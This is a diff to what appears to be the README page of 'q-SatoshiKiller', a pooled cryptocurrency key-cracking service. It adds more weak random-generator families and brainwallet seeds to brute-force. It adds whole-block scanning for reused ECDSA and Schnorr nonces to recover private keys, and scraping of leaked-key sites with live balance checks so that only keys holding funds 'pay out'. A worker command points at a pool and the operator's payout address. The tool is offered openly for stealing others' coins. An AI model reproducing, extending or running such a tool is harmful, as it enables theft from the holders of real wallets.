@@ -65,9 +65,11 @@ cd q-SatoshiKiller
 pip install -r requirements.txt
 
 # weak-key pattern worker (server assigns uncovered index ranges
-# across ~30 generator families: MT19937, LCG, xorshift, java.util.Random,
+# across ~34 generator families: MT19937, LCG, xorshift, java.util.Random,
 # glibc random, .NET System.Random, drand48, Ruby, PCG, splitmix,
-# BIP39 weak seeds, rockyou passphrases & more):
+# V8 Math.random (xorshift128+), PHP mt_rand, Python random.seed,
+# multi-word phrase brainwallets, BIP39 weak seeds (4 derivation
+# paths), rockyou passphrases & more):
 python -m kpool.scanworker --pool <b>HOST:PORT</b> \
     --worker <b>YOUR_BTC_ADDRESS</b> --watchlist watchlist.txt \
     --pattern mt32 --workers 6
@@ -109,8 +111,10 @@ python -m kpool.scanworker --pool <b>HOST:PORT</b> \
 <div class="card">
   <p>Workers pull transaction histories for target address lists
   (rich-list dumps, puzzle addresses) <b>or scan whole blocks</b>
-  (~2&nbsp;blocks/unit, every signature in them), extract every
-  <code>(pubkey, r, s, sighash)</code> signature, and the server flags
+  (~2&nbsp;blocks/unit recent + an archival sweep of older blocks,
+  every signature in them — including <b>Taproot/Schnorr</b> key-path
+  spends), extract every <code>(pubkey, r, s, sighash)</code>
+  signature, and the server flags
   <b>duplicate <code>r</code> values</b> — reused signing nonces let it
   recover the private key algebraically. No watchlist or GPU needed;
   it's network/API-bound:</p>
@@ -124,9 +128,9 @@ python -m kpool.scanworker --pool <b>HOST:PORT</b> \
 
 <h2>5 · Web pool (keyspace site scraping)</h2>
 <div class="card">
-  <p>Workers scrape paginated private-key directory sites
-  (allprivatekeys.com-style WIF listings, <b>leaked-key</b> and
-  <b>brainwallet-with-balance</b> pages), extract every candidate key,
+  <p>Workers scrape <b>curated</b> private-key directory pages —
+  <b>leaked-key</b> and <b>brainwallet-with-balance</b> listings on
+  sites like allprivatekeys.com — extract every candidate key,
   and check it against the watchlist — plus a live Esplora balance
   re-check on "with balance" sources, so only <i>currently</i> unspent
   keys pay out. Server re-validates every hit:</p>
